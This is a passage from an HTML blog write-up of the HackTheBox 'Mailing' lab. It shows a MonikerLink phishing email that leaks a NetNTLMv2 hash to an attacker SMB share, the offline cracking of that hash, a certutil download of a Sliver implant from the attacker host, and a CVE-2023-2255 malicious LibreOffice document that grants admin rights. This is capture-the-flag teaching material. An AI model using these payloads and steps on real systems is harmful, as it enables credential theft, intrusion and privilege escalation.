+                <p>The first round got no callback. The reason is that <code>swaks</code> sends <code>text/plain</code> by default, so the mail client displays the anchor as literal text and there is nothing to click. Adding a <code>Content-Type: text/html</code> header makes the client render it as a real hyperlink:</p>
+
+                <pre><code>[Mailing] swaks --server mailing.htb --port 25 --auth LOGIN --auth-user administrator@mailing.htb --auth-password 'homenetworkingadministrator' --from administrator@mailing.htb --to maya@mailing.htb --header "Subject: teste" --body '*&lt;a href="file:///\\10.10.14.241\share\test.rtf!something"&gt;CLICK ME&lt;/a&gt;*'  --add-header "Content-Type: text/html"
+=== Trying mailing.htb:25...
+=== Connected to mailing.htb.
+&lt;-  220 mailing.htb ESMTP
+ -&gt; EHLO ubuntu
+&lt;-  250-mailing.htb
+&lt;-  250-SIZE 20480000
+&lt;-  250-AUTH LOGIN PLAIN
+&lt;-  250 HELP
+ -&gt; AUTH LOGIN
+&lt;-  334 VXNlcm5hbWU6
+ -&gt; YWRtaW5pc3RyYXRvckBtYWlsaW5nLmh0Yg==
+&lt;-  334 UGFzc3dvcmQ6
+ -&gt; aG9tZW5ldHdvcmtpbmdhZG1pbmlzdHJhdG9y
+&lt;-  235 authenticated.
+ -&gt; MAIL FROM:&lt;administrator@mailing.htb&gt;
+&lt;-  250 OK
+ -&gt; RCPT TO:&lt;maya@mailing.htb&gt;
+&lt;-  250 OK
+ -&gt; DATA
+&lt;-  354 OK, send.
+ -&gt; Date: Wed, 02 Dec 2026 14:46:23 -0300
+ -&gt; To: maya@mailing.htb
+ -&gt; From: administrator@mailing.htb
+ -&gt; Subject: teste
+ -&gt; Message-Id: &lt;20261202144623.206115@ubuntu&gt;
+ -&gt; X-Mailer: swaks v20240103.0 jetmore.org/john/code/swaks/
+ -&gt; Content-Type: text/html
+ -&gt;
+ -&gt; *&lt;a href="file:///\\10.10.14.241\share\test.rtf!something"&gt;CLICK ME&lt;/a&gt;*
+ -&gt;
+ -&gt;
+ -&gt; .
+&lt;-  250 Queued (1.156 seconds)
+ -&gt; QUIT
+&lt;-  221 goodbye
+=== Connection closed with remote host.</code></pre>
+
+                <img src="../../images/hackthebox/mailing/swaks.png" alt="swaks sending the HTML MonikerLink email to maya" style="max-width: 100%; margin: 20px 0;">
+
+                <p>A moment later maya's client follows the link and authenticates to my share:</p>
+
+                <pre><code>(env) [Mailing] sudo env/bin/smbserver.py share smbteste/ -smb2support -debug
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+[+] Impacket Library Installation Path: /home/ribeirin/Documents/machines/htb/doing/Mailing/env/lib/python3.14/site-packages/impacket
+[*] Config file parsed
+[+] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0
+[+] Callback added for UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0
+[*] Config file parsed
+[*] Config file parsed
+[*] Config file parsed
+[*] Config file parsed
+[*] Config file parsed
+
+[*] Incoming connection (10.129.109.254,59128)
+[*] AUTHENTICATE_MESSAGE (MAILING\maya,MAILING)
+[*] User MAILING\maya authenticated successfully
+[*] maya::MAILING:aaaaaaaaaaaaaaaa:3228477cd3689dca0aa43fa2ed694a3f:010100000000000080a943158582dd014ee38926efba38c2000000000200100051005200520042005600480049004a000400100051005200520042005600480049004a00010010004300480048004700440044004900500003001000430048004800470044004400490050000700080080a943158582dd01060004000200000008003000300000000000000000000000002000008e9cfdbddba79bbaea199d5023d599ad26c4d588b1a2898c3937c0ad28bfb03b0a001000000000000000000000000000000000000900220063006900660073002f00310030002e00310030002e00310034002e003200340031000000000000000000
+[*] MAILING\maya: smb2TreeConnect: \\10.10.14.241\IPC$
+[*] MAILING\maya: Connecting Share(1:IPC$)
+[*] MAILING\maya: smb2TreeConnect: \\10.10.14.241\share
+[*] MAILING\maya: Connecting Share(2:share)
+[*] MAILING\maya: smb2Create: .
+[*] MAILING\maya: smb2Create: .
+[*] MAILING\maya: smb2QueryInfo: smbteste/.
+[*] MAILING\maya: smb2QueryInfo: smbteste/.
+[*] MAILING\maya: smb2Close: smbteste/.
+[*] MAILING\maya: smb2Create: srvsvc
+[*] MAILING\maya: smb2Create: srvsvc
+[*] MAILING\maya: smb2QueryInfo: srvsvc
+[*] MAILING\maya: smb2QueryInfo: srvsvc
+[*] MAILING\maya: smb2QueryInfo: srvsvc
+[*] MAILING\maya: smb2QueryInfo: srvsvc
+[*] MAILING\maya: smb2Write: srvsvc
+[*] MAILING\maya: smb2Read: srvsvc
+[*] MAILING\maya: smb2Write: srvsvc
+[*] NetrGetShareInfo Level: 1
+[*] MAILING\maya: smb2Read: srvsvc</code></pre>
+
+                <img src="../../images/hackthebox/mailing/ntlmhashmaya.png" alt="Impacket smbserver capturing maya's NetNTLMv2 hash" style="max-width: 100%; margin: 20px 0;">
+
+                <p>A NetNTLMv2 response cannot be passed like an NT hash, but it can be cracked offline, and maya's password is in rockyou:</p>
+
+                <pre><code>[Mailing] hashcat --identify ntlmhash
+The following hash-mode match the structure of your input hash:
+
+      # | Name                                                       | Category
+  ======+============================================================+======================================
+   5600 | NetNTLMv2                                                  | Network Protocol
+
+[Mailing] hashcat -m 5600 ntlmhash /usr/share/wordlists/rockyou.txt
+hashcat (v7.1.2-382-g2d71af371) starting
+
+OpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 18.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================================
+* Device #01: cpu-haswell-12th Gen Intel(R) Core(TM) i5-12450H, 6565/13130 MB (2048 MB allocatable), 12MCU
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+Minimum salt length supported by kernel: 0
+Maximum salt length supported by kernel: 256
+
+Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 1
+
+Optimizers applied:
+* Zero-Byte
+* Not-Iterated
+* Single-Hash
+* Single-Salt
+
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+
+Watchdog: Temperature abort trigger set to 90c
+
+Host memory allocated for this attack: 515 MB (2450 MB free)
+
+Dictionary cache hit:
+* Filename..: /usr/share/wordlists/rockyou.txt
+* Passwords.: 14344384
+* Bytes.....: 139921497
+* Keyspace..: 14344384
+
+MAYA::MAILING:aaaaaaaaaaaaaaaa:3228477cd3689dca0aa43fa2ed694a3f:010100000000000080a943158582dd014ee38926efba38c2000000000200100051005200520042005600480049004a000400100051005200520042005600480049004a00010010004300480048004700440044004900500003001000430048004800470044004400490050000700080080a943158582dd01060004000200000008003000300000000000000000000000002000008e9cfdbddba79bbaea199d5023d599ad26c4d588b1a2898c3937c0ad28bfb03b0a001000000000000000000000000000000000000900220063006900660073002f00310030002e00310030002e00310034002e003200340031000000000000000000:m4y4ngs4ri
+
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 5600 (NetNTLMv2)
+Hash.Target......: MAYA::MAILING:aaaaaaaaaaaaaaaa:3228477cd3689dca0aa4...000000
+Time.Started.....: Wed Dec  2 14:49:22 2026 (2 secs)
+Time.Estimated...: Wed Dec  2 14:49:24 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#01........:  4326.5 kH/s (1.98ms) @ Accel:1024 Loops:1 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 5935104/14344384 (41.38%)
+Rejected.........: 0/5935104 (0.00%)
+Restore.Point....: 5922816/14344384 (41.29%)
+Restore.Sub.#01..: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidate.Engine.: Device Generator
+Candidates.#01...: ma9ro9ta@ka@1599 -&gt; m3804945
+Hardware.Mon.#01.: Temp: 88c Util: 71%
+
+Started: Wed Dec  2 14:49:12 2026
+Stopped: Wed Dec  2 14:49:24 2026</code></pre>
+
+                <p>WinRM is open and maya is allowed to use it, which gives a shell:</p>
+
+                <pre><code>[Mailing] evil-winrm -i mailing.htb -u maya -p 'm4y4ngs4ri'
+
+Evil-WinRM shell v4.1
+
+Info: Establishing connection to remote endpoint
+
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\maya\Documents&gt;</code></pre>
+
+                <p>The user flag is on maya's desktop:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\Users\maya\Desktop&gt; dir -force
+
+
+    Directory: C:\Users\maya\Desktop
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a-hs-         2/28/2024   7:33 PM            282 desktop.ini
+-a----         2/28/2024   7:34 PM           2350 Microsoft Edge.lnk
+-ar---         12/2/2026   3:03 PM             34 user.txt</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>Enumerating installed software</h3>
+
+                <p>For a more comfortable session I generated a Sliver mTLS implant (<code>generate --mtls 10.10.14.241:8443</code> plus an <code>mtls</code> listener), served it over HTTP and pulled it down with <code>certutil</code>, which gave me a Sliver session as maya:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\Users\maya\Documents&gt; certutil -urlcache -split -f "http://10.10.14.241:8000/payload.exe" implant.exe
+****  Online  ****
+  000000  ...
+  f10400
+CertUtil: -URLCache command completed successfully.</code></pre>
+
+                <p>The process list confirms the mail side of the story (<code>hMailServer.exe</code>, and <code>HxOutlook.exe</code>, the Windows Mail client that clicked my link). <code>Program Files</code> holds a few non-default applications worth checking: Git, .NET, LibreOffice, VMware Tools and OpenSSL.</p>
+
+                <pre><code>[127.0.0.1] sliver (READY_DORY) &gt; ls 'Program Files'
+
+C:\Program Files (29 items, 8.2 KiB)
+====================================
+dr-xr-xr-x  .                                            &lt;dir&gt;  Wed Mar 13 16:49:28 +0100 2024
+?rw-rw-rw-  Archivos comunes                             0 B    Tue Feb 27 16:26:08 +0100 2024
+drwxrwxrwx  Common Files                                 &lt;dir&gt;  Tue Feb 27 17:30:49 +0100 2024
+-rw-rw-rw-  desktop.ini                                  174 B  Sat Dec 07 10:12:42 +0100 2019
+drwxrwxrwx  dotnet                                       &lt;dir&gt;  Sun Mar 03 16:40:20 +0100 2024
+drwxrwxrwx  Git                                          &lt;dir&gt;  Sun Mar 03 16:32:22 +0100 2024
+drwxrwxrwx  Internet Explorer                            &lt;dir&gt;  Mon Apr 29 17:54:57 +0100 2024
+drwxrwxrwx  LibreOffice                                  &lt;dir&gt;  Mon Mar 04 18:57:06 +0100 2024
+drwxrwxrwx  Microsoft Update Health Tools                &lt;dir&gt;  Sun Mar 03 16:06:47 +0100 2024
+drwxrwxrwx  ModifiableWindowsApps                        &lt;dir&gt;  Sat Dec 07 10:14:52 +0100 2019
+drwxrwxrwx  MSBuild                                      &lt;dir&gt;  Tue Feb 27 16:58:13 +0100 2024
+drwxrwxrwx  OpenSSL-Win64                                &lt;dir&gt;  Tue Feb 27 17:30:49 +0100 2024
+drwxrwxrwx  PackageManagement                            &lt;dir&gt;  Wed Mar 13 16:49:28 +0100 2024
+drwxrwxrwx  Reference Assemblies                         &lt;dir&gt;  Tue Feb 27 16:58:13 +0100 2024
+drwxrwxrwx  RUXIM                                        &lt;dir&gt;  Wed Mar 13 16:48:03 +0100 2024
+drwxrwxrwx  Uninstall Information                        &lt;dir&gt;  Tue Feb 27 16:25:11 +0100 2024
+drwxrwxrwx  VMware                                       &lt;dir&gt;  Tue Feb 27 16:32:55 +0100 2024
+drwxrwxrwx  Windows Defender                             &lt;dir&gt;  Sun Mar 03 17:13:53 +0100 2024
+drwxrwxrwx  Windows Defender Advanced Threat Protection  &lt;dir&gt;  Mon Apr 29 17:54:57 +0100 2024
+drwxrwxrwx  Windows Mail                                 &lt;dir&gt;  Sun Mar 03 17:13:53 +0100 2024
+drwxrwxrwx  Windows Media Player                         &lt;dir&gt;  Sun Mar 03 17:13:53 +0100 2024
+drwxrwxrwx  Windows Multimedia Platform                  &lt;dir&gt;  Mon Apr 29 17:54:57 +0100 2024
+drwxrwxrwx  Windows NT                                   &lt;dir&gt;  Tue Feb 27 16:26:08 +0100 2024
+drwxrwxrwx  Windows Photo Viewer                         &lt;dir&gt;  Sun Mar 03 17:13:53 +0100 2024
+drwxrwxrwx  Windows Portable Devices                     &lt;dir&gt;  Mon Apr 29 17:54:57 +0100 2024
+drwxrwxrwx  Windows Security                             &lt;dir&gt;  Sat Dec 07 10:31:03 +0100 2019
+drwxrwxrwx  Windows Sidebar                              &lt;dir&gt;  Sat Dec 07 10:31:03 +0100 2019
+drwxrwxrwx  WindowsApps                                  &lt;dir&gt;  Tue Apr 30 06:46:12 +0100 2024
+drwxrwxrwx  WindowsPowerShell                            &lt;dir&gt;  Wed Mar 13 16:49:28 +0100 2024</code></pre>
+
+                <p>I pulled the version of each candidate:</p>
+
+                <pre><code>[127.0.0.1] sliver (READY_DORY) &gt; execute cmd.exe /c 'git --version'
+
+[*] Execute: cmd.exe [/c git --version]
+[*] Output:
+git version 2.44.0.windows.1
+
+[127.0.0.1] sliver (READY_DORY) &gt; execute cmd.exe /c 'dotnet --version'
+
+[*] Execute: cmd.exe [/c dotnet --version]
+[*] Output:
+8.0.201
+
+[127.0.0.1] sliver (READY_DORY) &gt; cat version.ini
+
+[Version]
+AllLanguages=en-US af am ar as ast be bg bn bn-IN bo br brx bs ca ca-valencia ckb cs cy da de dgo dsb dz el en-GB en-ZA eo es et eu fa fi fr fur fy ga gd gl gu gug he hsb hi hr hu id is it ja ka kab kk km kmr-Latn kn ko kok ks lb lo lt lv mai mk ml mn mni mr my nb ne nl nn nr nso oc om or pa-IN pl pt pt-BR ro ru rw sa-IN sat sd sr-Latn si sid sk sl sq sr ss st sv sw-TZ szl ta te tg th tn tr ts tt ug uk uz ve vec vi xh zh-CN zh-TW zu
+buildid=43e5fcfbbadd18fccee5a6f42ddd533e40151bcf
+ExtensionUpdateURL=https://updateexte.libreoffice.org/ExtensionUpdateService/check.Update
+MsiProductVersion=7.4.0.1
+ProductCode={A3C6520A-E485-47EE-98CC-32D6BB0529E4}
+ReferenceOOoMajorMinor=4.1
+UpdateChannel=
+UpdateID=LibreOffice_7_en-US_af_am_ar_as_ast_be_bg_bn_bn-IN_bo_br_brx_bs_ca_ca-valencia_ckb_cs_cy_da_de_dgo_dsb_dz_el_en-GB_en-ZA_eo_es_et_eu_fa_fi_fr_fur_fy_ga_gd_gl_gu_gug_he_hsb_hi_hr_hu_id_is_it_ja_ka_kab_kk_km_kmr-Latn_kn_ko_kok_ks_lb_lo_lt_lv_mai_mk_ml_mn_mni_mr_my_nb_ne_nl_nn_nr_nso_oc_om_or_pa-IN_pl_pt_pt-BR_ro_ru_rw_sa-IN_sat_sd_sr-Latn_si_sid_sk_sl_sq_sr_ss_st_sv_sw-TZ_szl_ta_te_tg_th_tn_tr_ts_tt_ug_uk_uz_ve_vec_vi_xh_zh-CN_zh-TW_zu
+UpdateURL=https://update.libreoffice.org/check.php
+UpgradeCode={4B17E523-5D91-4E69-BD96-7FD81CFA81BB}
+UpdateUserAgent=&lt;PRODUCT&gt; (${buildid}; ${_OS}; ${_ARCH}; &lt;OPTIONAL_OS_HW_DATA&gt;)
+Vendor=The Document Foundation</code></pre>
+
+                <p>Git 2.44.0 has CVE-2024-32002, but that is RCE triggered by cloning a malicious repository, which does not help here, and nothing public existed for the .NET version. <strong>LibreOffice 7.4.0.1</strong> is the interesting one: it is vulnerable to <strong>CVE-2023-2255</strong>, where a document containing a floating frame linked to an external resource loads that link without asking the user. A crafted <code>.odt</code> therefore executes a command the moment someone opens it. The <a href="https://github.com/elweth-sec/CVE-2023-2255/">elweth-sec PoC</a> just takes a template ODT, writes the URL-encoded command into the <code>%PAYLOAD%</code> placeholder of its <code>content.xml</code>, and zips it back up.</p>
+
+                <h3>Who opens documents</h3>
+
+                <p>A malicious document is only useful if a privileged user opens it. The scheduled tasks answer that. <code>MailPython</code> runs <code>mail.py</code> as maya at logon, which is very likely the bot that read my email. <code>Test</code> runs as <strong>localadmin</strong> and calls a script named <code>soffice.ps1</code>, which is the LibreOffice binary name:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\users\maya\Documents&gt; schtasks /query /fo LIST /v
+
+Folder: \
+HostName:                             MAILING
+TaskName:                             \MailPython
+Next Run Time:                        N/A
+Status:                               Ready
+Logon Mode:                           Interactive only
+Last Run Time:                        2026-12-02 6:46:27 PM
+Last Result:                          0
+Author:                               MAILING\maya
+Task To Run:                          python.exe C:\Users\maya\Documents\mail.py
+Start In:                             N/A
+Comment:                              N/A
+Scheduled Task State:                 Enabled
+Idle Time:                            Disabled
+Power Management:                     Stop On Battery Mode
+Run As User:                          maya
+Delete Task If Not Rescheduled:       Disabled
+Stop Task If Runs X Hours and X Mins: Disabled
+Schedule:                             Scheduling data is not available in this format.
+Schedule Type:                        At logon time
+Start Time:                           N/A
+Start Date:                           N/A
+End Date:                             N/A
+Days:                                 N/A
+Months:                               N/A
+Repeat: Every:                        N/A
+Repeat: Until: Time:                  N/A
+Repeat: Until: Duration:              N/A
+Repeat: Stop If Still Running:        N/A
+
+HostName:                             MAILING
+TaskName:                             \Test
+Next Run Time:                        N/A
+Status:                               Ready
+Logon Mode:                           Interactive/Background
+Last Run Time:                        2026-12-02 8:32:24 PM
+Last Result:                          0
+Author:                               MAILING\maya
+Task To Run:                          C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -ExecutionPolicy Bypass -File C:\Users\localadmin\Documents\scripts\soffice.ps1
+Start In:                             N/A
+Comment:                              N/A
+Scheduled Task State:                 Enabled
+Idle Time:                            Disabled
+Power Management:                     Stop On Battery Mode
+Run As User:                          localadmin
+Delete Task If Not Rescheduled:       Disabled
+Stop Task If Runs X Hours and X Mins: Disabled
+Schedule:                             Scheduling data is not available in this format.
+Schedule Type:                        At logon time
+Start Time:                           N/A
+Start Date:                           N/A
+End Date:                             N/A
+Days:                                 N/A
+Months:                               N/A
+Repeat: Every:                        N/A
+Repeat: Until: Time:                  N/A
+Repeat: Until: Duration:              N/A
+Repeat: Stop If Still Running:        N/A</code></pre>
+
+                <p>The script itself sits in localadmin's profile, so I need to guess which documents it opens. The root of <code>C:\</code> has a non-standard folder, <code>Important Documents</code>:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\users\maya\Documents&gt; Get-ChildItem C:\ -Directory -Force | Select-Object Name
+
+Name
+----
+$Recycle.Bin
+$WinREAgent
+Archivos de programa
+cleanup
+Documents and Settings
+Important Documents
+inetpub
+PerfLogs
+PHP
+Program Files
+Program Files (x86)
+ProgramData
+Recovery
+System Volume Information
+Users
+Windows
+wwwroot</code></pre>
+
+                <p>And maya has Modify rights on it:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\&gt; icacls 'Important Documents'
+Important Documents MAILING\maya:(OI)(CI)(M)
+                    BUILTIN\Administradores:(I)(OI)(CI)(F)
+                    NT AUTHORITY\SYSTEM:(I)(OI)(CI)(F)
+                    BUILTIN\Usuarios:(I)(OI)(CI)(RX)
+                    NT AUTHORITY\Usuarios autentificados:(I)(M)
+                    NT AUTHORITY\Usuarios autentificados:(I)(OI)(CI)(IO)(M)</code></pre>
+
+                <h3>Malicious .odt to Administradores</h3>
+
+                <p>The ACL output also shows that Windows is in Spanish, so the local admin group is <strong>Administradores</strong>, not <code>Administrators</code>, and the payload has to use that name. Python is installed for maya, so I build the document on the box and drop it in the folder:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\users\maya\documents&gt; python.exe CVE-2023-2255.py --cmd 'net localgroup Administradores maya /add' --output malicious.odt
+File malicious.odt has been created !
+*Evil-WinRM* PS C:\users\maya\documents&gt; copy C:\Users\maya\Documents\malicious.odt "C:\Important Documents\"
+*Evil-WinRM* PS C:\users\maya\documents&gt; dir -Force "C:\Important Documents\"
+
+
+    Directory: C:\Important Documents
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         12/2/2026   8:50 PM          30528 malicious.odt</code></pre>
+
+                <p>Checking right away, maya is not in the group yet. A little later the file is gone from the folder (localadmin's task picked it up) and maya is a member:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\users\maya\documents&gt; net localgroup Administradores
+Alias name     Administradores
+Comment        Los administradores tienen acceso completo y sin restricciones al equipo o dominio
+
+Members
+
+-------------------------------------------------------------------------------
+Administrador
+localadmin
+The command completed successfully.
+
+*Evil-WinRM* PS C:\users\maya\documents&gt;
+*Evil-WinRM* PS C:\users\maya\documents&gt; dir -Force "C:\Important Documents\"
+*Evil-WinRM* PS C:\users\maya\documents&gt; net localgroup Administradores
+Alias name     Administradores
+Comment        Los administradores tienen acceso completo y sin restricciones al equipo o dominio
+
+Members
+
+-------------------------------------------------------------------------------
+Administrador
+localadmin
+maya
+The command completed successfully.</code></pre>
+
+                <p>Group membership is baked into the access token at logon, so the current WinRM session still has maya's old, unprivileged token, and <code>whoami /priv</code> shows only four privileges. Exiting and reconnecting creates a new logon with the admin group, and <code>whoami /priv</code> now lists the full administrator set (<code>SeDebugPrivilege</code>, <code>SeBackupPrivilege</code>, <code>SeImpersonatePrivilege</code> and the rest):</p>
+
+                <pre><code>*Evil-WinRM* PS C:\users\maya\documents&gt; whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                                  State
+============================= ============================================ =======
+SeChangeNotifyPrivilege       Omitir comprobaci¢n de recorrido             Enabled
+SeUndockPrivilege             Quitar equipo de la estaci¢n de acoplamiento Enabled
+SeIncreaseWorkingSetPrivilege Aumentar el espacio de trabajo de un proceso Enabled
+SeTimeZonePrivilege           Cambiar la zona horaria                      Enabled
+*Evil-WinRM* PS C:\users\maya\documents&gt; exit
+
+Info: Exiting with code 0
+[Mailing] evil-winrm -i mailing.htb -u maya -p 'm4y4ngs4ri'
+
+Evil-WinRM shell v4.1
+
+Info: Establishing connection to remote endpoint
+
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\maya\Documents&gt; whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                            Description                                                         State
+========================================= =================================================================== =======
+SeIncreaseQuotaPrivilege                  Ajustar las cuotas de la memoria para un proceso                    Enabled
+SeSecurityPrivilege                       Administrar registro de seguridad y auditor¡a                       Enabled
+SeTakeOwnershipPrivilege                  Tomar posesi¢n de archivos y otros objetos                          Enabled
+SeLoadDriverPrivilege                     Cargar y descargar controladores de dispositivo                     Enabled
+SeSystemProfilePrivilege                  Generar perfiles del rendimiento del sistema                        Enabled
+SeSystemtimePrivilege                     Cambiar la hora del sistema                                         Enabled
+SeProfileSingleProcessPrivilege           Generar perfiles de un solo proceso                                 Enabled
+SeIncreaseBasePriorityPrivilege           Aumentar prioridad de programaci¢n                                  Enabled
+SeCreatePagefilePrivilege                 Crear un archivo de paginaci¢n                                      Enabled
+SeBackupPrivilege                         Hacer copias de seguridad de archivos y directorios                 Enabled
+SeRestorePrivilege                        Restaurar archivos y directorios                                    Enabled
+SeShutdownPrivilege                       Apagar el sistema                                                   Enabled
+SeDebugPrivilege                          Depurar programas                                                   Enabled
+SeSystemEnvironmentPrivilege              Modificar valores de entorno firmware                               Enabled
+SeChangeNotifyPrivilege                   Omitir comprobaci¢n de recorrido                                    Enabled
+SeRemoteShutdownPrivilege                 Forzar cierre desde un sistema remoto                               Enabled
+SeUndockPrivilege                         Quitar equipo de la estaci¢n de acoplamiento                        Enabled
+SeManageVolumePrivilege                   Realizar tareas de mantenimiento del volumen                        Enabled
+SeImpersonatePrivilege                    Suplantar a un cliente tras la autenticaci¢n                        Enabled
+SeCreateGlobalPrivilege                   Crear objetos globales                                              Enabled
+SeIncreaseWorkingSetPrivilege             Aumentar el espacio de trabajo de un proceso                        Enabled
+SeTimeZonePrivilege                       Cambiar la zona horaria                                             Enabled
+SeCreateSymbolicLinkPrivilege             Crear v¡nculos simb¢licos                                           Enabled
+SeDelegateSessionUserImpersonatePrivilege Obt‚n un token de suplantaci¢n para otro usuario en la misma sesi¢n Enabled</code></pre>
+
+                <p>As an administrator, localadmin's desktop is readable and holds the root flag:</p>
+
+                <pre><code>*Evil-WinRM* PS C:\users\localadmin\desktop&gt; dir
+
+
+    Directory: C:\users\localadmin\desktop
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         2/27/2024   4:30 PM           2350 Microsoft Edge.lnk
+-ar---         12/2/2026   3:03 PM             34 root.txt</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Mailing</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
